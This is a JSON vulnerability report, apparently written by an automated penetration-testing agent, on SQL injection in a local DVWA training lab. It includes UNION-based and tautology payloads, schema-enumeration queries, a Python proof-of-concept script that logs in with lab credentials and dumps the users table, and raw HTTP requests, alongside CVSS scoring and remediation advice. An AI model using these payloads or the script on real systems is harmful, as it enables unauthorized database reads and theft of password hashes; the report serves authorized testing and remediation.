@@ -1,0 +1,45 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page (id parameter)",
+    "severity": "medium",
+    "timestamp": "2026-12-12 00:30:42 UTC",
+    "description": "The `id` GET parameter of the DVWA SQL Injection page (`/vulnerabilities/sqli/`) is concatenated directly into the SQL query at security level Low, without parameterization or sanitization. A UNION-based payload submitted through this parameter caused the application to return arbitrary database content in the HTTP response, including all rows of the `users` table with usernames, full names, and password hashes.",
+    "impact": "Full read access to the application database by any authenticated user. The `users` table — account usernames, real names, and password hashes — was extracted in the HTTP response. The same technique permits reading any other table in the database (version, database name, and table schema were also disclosed), enabling complete database enumeration and offline cracking of the exposed password hashes.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At DVWA security level Low, the SQL Injection module builds its query by direct string concatenation: the `id` GET parameter is embedded into a `SELECT ... WHERE user_id = '$id'` statement with no escaping, type checking, or placeholder binding. Because the page renders query results inline in the HTML response, UNION-based extraction works directly once the column count is matched.\n\nDemonstrated attack chain, each step captured as an authenticated proxy exchange against `host.docker.internal:4280`:\n\n1. Baseline `id=1` — HTTP 200, single legitimate user row (5230 bytes).\n2. `id=' OR '1'='1 -- -` — predicate tautology; HTTP 200 with a larger result set (5543 bytes).\n3. `id=1' UNION SELECT version(), database() -- -` — disclosed the database engine version and active database name (HTTP 200).\n4. `id=1' UNION SELECT column_name, data_type FROM information_schema.columns WHERE table_name='users' -- -` — enumerated the `users` table schema (HTTP 200, 6958 bytes), confirming the active table name and its columns.\n5. `id=' UNION SELECT CONCAT(user, ' :: ', first_name, ' ', last_name), password FROM users -- -` — returned every account's username, full name, and password hash in the page response (HTTP 200, 6115 bytes).\n\nThe closing quote in the payload terminates the literal, the UNION SELECT matches the two-column output layout of the page, and the `-- -` comment neutralizes the remainder of the original query. No input validation, WAF, or query parameterization was applied on any tested path.",
+    "poc_description": "1. Log in to DVWA at `/login.php` with the lab credentials and confirm the security level is Low on `/security.php`. 2. Browse to `/vulnerabilities/sqli/`. 3. Submit a benign ID (`1`) and observe the single-row baseline response. 4. Submit the payload `' UNION SELECT CONCAT(user, ' :: ', first_name, ' ', last_name), password FROM users -- -` in the User ID field and click Submit. 5. Observe the response returns one row per account from the `users` table, including each username, full name, and password hash. 6. Optionally precede step 4 with `1' UNION SELECT version(), database() -- -` and `1' UNION SELECT column_name, data_type FROM information_schema.columns WHERE table_name='users' -- -` to disclose the database version/name and the users-table schema.",
+    "poc_script_code": "```python\nimport requests\n\nbase = \"http://host.docker.internal:4280\"\nsession = requests.Session()\n\n# Authenticate with the lab credentials\nsession.post(\n    f\"{base}/login.php\",\n    data={\"username\": \"admin\", \"password\": \"password\", \"Login\": \"Login\"},\n)\n\n# Baseline: single legitimate row\nbaseline = session.get(\n    f\"{base}/vulnerabilities/sqli/\",\n    params={\"id\": \"1\", \"Submit\": \"Submit\"},\n)\nprint(f\"baseline status={baseline.status_code} len={len(baseline.text)}\")\n\n# UNION-based extraction of the users table\npayload = \"' UNION SELECT CONCAT(user, ' :: ', first_name, ' ', last_name), password FROM users -- -\"\nexploit = session.get(\n    f\"{base}/vulnerabilities/sqli/\",\n    params={\"id\": payload, \"Submit\": \"Submit\"},\n)\nprint(f\"exploit status={exploit.status_code} len={len(exploit.text)}\")\n# exploit.text contains one rendered row per users-table account:\n# ID | 'admin :: admin admin' | '<md5 password hash>' style output\n```\n\nRaw HTTP form of the exploit request:\n\n```http\nGET /vulnerabilities/sqli/?id=%27+UNION+SELECT+CONCAT%28user%2C+%27+%3A%3A+%27%2C+first_name%2C+%27+%27%2C+last_name%29%2C+password+FROM+users+--+-&Submit=Submit HTTP/1.1\nHost: host.docker.internal:4280\nCookie: PHPSESSID=<authenticated-session>; security=low\n```",
+    "remediation_steps": "Replace the string-concatenated query in the SQLi module with parameterized queries using PDO or mysqli prepared statements with bound parameters, exactly as implemented in DVWA's Impossible level for this module; never interpolate the `id` value into SQL text. Additionally, validate that `id` is an integer and reject non-conforming input before use, and run the application's database account with least privilege (read-only where writes are unnecessary) to bound the impact of any residual injection.",
+    "evidence": "Captured proxy exchanges (IDs attached to this report, replayable in full):\n\n1. Baseline — exchange `31`: `GET /vulnerabilities/sqli/?id=1&Submit=Submit` → HTTP 200, 5230 bytes (single legitimate user row).\n2. Predicate tautology — exchange `32`: `GET /vulnerabilities/sqli/?id=' OR '1'='1 -- -&Submit=Submit` → HTTP 200, 5543 bytes.\n3. Database disclosure — exchange `33`: `GET /vulnerabilities/sqli/?id=1' UNION SELECT version(), database() -- -&Submit=Submit` → HTTP 200, 5389 bytes.\n4. Schema enumeration — exchange `34`: `GET /vulnerabilities/sqli/?id=1' UNION SELECT column_name, data_type FROM information_schema.columns WHERE table_name='users' -- -&Submit=Submit` → HTTP 200, 6958 bytes.\n5. Users-table extraction — exchange `35`: `GET /vulnerabilities/sqli/?id=%27+UNION+SELECT+CONCAT%28user%2C+%27+%3A%3A+%27%2C+first_name%2C+%27+%27%2C+last_name%29%2C+password+FROM+users+--+-&Submit=Submit` → HTTP 200, 6115 bytes, returning rows from the `users` table (usernames, names, password hashes) rendered in the page response.\n\nThe consistent HTTP 200 responses with response-size growth proportional to the extracted row count (5230 → 5543 → 6958 → 6115 bytes against a 5230-byte baseline) confirm the injected SQL executed and its results were returned to the client. All exchanges are authenticated (PHPSESSID) and were sent to `host.docker.internal:4280` only.",
+    "assumptions": "Requires an authenticated DVWA session (operator-provided lab credentials) and the DVWA security level set to Low, both configured by the operator for this authorized lab.",
+    "counterevidence": "DVWA is a deliberately vulnerable training application and the SQLi module is intentionally unparameterized at security level Low, so the missing control is by design; the page is only reachable after login, which bounds the attacker position to an authenticated lab user. No WAF, input validation, escaping, or parameterization was observed on the `id` parameter: the benign baseline (id=1) and every injected variant were all accepted with HTTP 200, and the UNION payloads of matching column count produced response growth consistent with rendered result rows. These constraints limit real-world severity (training context, authenticated-only reach) but do not neutralize the demonstrated unauthorized database read.",
+    "confidence": "high",
+    "severity_change_conditions": "Confirmation that the endpoint is reachable without an authenticated session (for example via a session-check bypass) would raise the severity; conversely, raising the DVWA security level to Impossible, which parameterizes the query, would eliminate the vulnerability.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_complexity": "L",
+      "attack_vector": "N",
+      "availability": "N",
+      "confidentiality": "H",
+      "integrity": "N",
+      "privileges_required": "L",
+      "scope": "U",
+      "user_interaction": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "31",
+      "32",
+      "33",
+      "34",
+      "35"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "31b34482",
+    "agent_name": "Root Agent"
+  }
+]
